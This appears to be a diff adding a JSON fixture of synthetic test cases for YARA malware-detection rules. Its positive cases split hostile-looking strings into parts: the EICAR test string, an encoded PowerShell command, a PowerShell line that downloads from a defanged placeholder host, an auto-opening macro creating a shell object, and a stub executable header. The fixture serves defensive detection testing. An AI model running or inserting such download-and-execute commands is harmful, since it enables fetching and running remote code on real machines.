@@ -1,0 +1,98 @@
+{
+  "schemaVersion": "1.2",
+  "engine": "yara",
+  "cases": [
+    {
+      "id": "yara-pos-eicar-amtso",
+      "mitre": "T1204",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["test_eicar_amtso"],
+      "payloadParts": [
+        "X5O!P%@AP[4\\PZX54(P^)7CC)7}$",
+        "EICAR-STANDARD-",
+        "ANTIVIRUS-TEST-FILE!$H+H*"
+      ]
+    },
+    {
+      "id": "yara-pos-ps-encoded",
+      "mitre": "T1059.001",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["suspicious_powershell_encoded"],
+      "payloadParts": [
+        "power",
+        "shell.exe -Encoded",
+        "Command SQBFAFgA"
+      ]
+    },
+    {
+      "id": "yara-pos-ps-download-b64",
+      "mitre": "T1059.001",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["suspicious_powershell_encoded"],
+      "payloadParts": [
+        "Power",
+        "Shell -NoProfile -Command \"[Text.Encoding]::UTF8.GetString([Convert]::",
+        "FromBase64String('QQ==')) ; (New-Object Net.WebClient).",
+        "DownloadString('hxxps://cdn.invalid/payload')\""
+      ]
+    },
+    {
+      "id": "yara-pos-office-macro",
+      "mitre": "T1204.002",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["office_macro_indicators"],
+      "payloadParts": [
+        "Sub Auto",
+        "Open()\n  Dim sh: Set sh = Create",
+        "Object(\"WScript.Shell\")\nEnd Sub"
+      ]
+    },
+    {
+      "id": "yara-pos-pe-header",
+      "mitre": "T1027",
+      "expected": "positive",
+      "source": "synthetic",
+      "expectedRuleIds": ["embedded_pe_header"],
+      "payloadParts": [
+        "M",
+        "Z\u0090\u0000\u0003\u0000\u0000\u0000SYNTHETIC_STUB_",
+        "This program cannot be run in DOS mode",
+        "\r\n$"
+      ]
+    },
+    {
+      "id": "yara-neg-ps-admin-clean",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadParts": [
+        "Get-Process | Sort-Object CPU -Descending | Select-Object -First 10"
+      ]
+    },
+    {
+      "id": "yara-neg-doc-autoopen-only",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadParts": [
+        "Documentacion defensiva: la rutina AutoOpen se analiza de forma estatica sin ejecutar scripts ni shells."
+      ]
+    },
+    {
+      "id": "yara-neg-plain-report",
+      "expected": "negative",
+      "source": "synthetic",
+      "payloadParts": [
+        "Informe tecnico de auditoria local sin ejecutables ni macros."
+      ]
+    },
+    {
+      "id": "yara-unk-empty",
+      "expected": "unknown",
+      "source": "synthetic",
+      "payloadParts": []
+    }
+  ]
+}
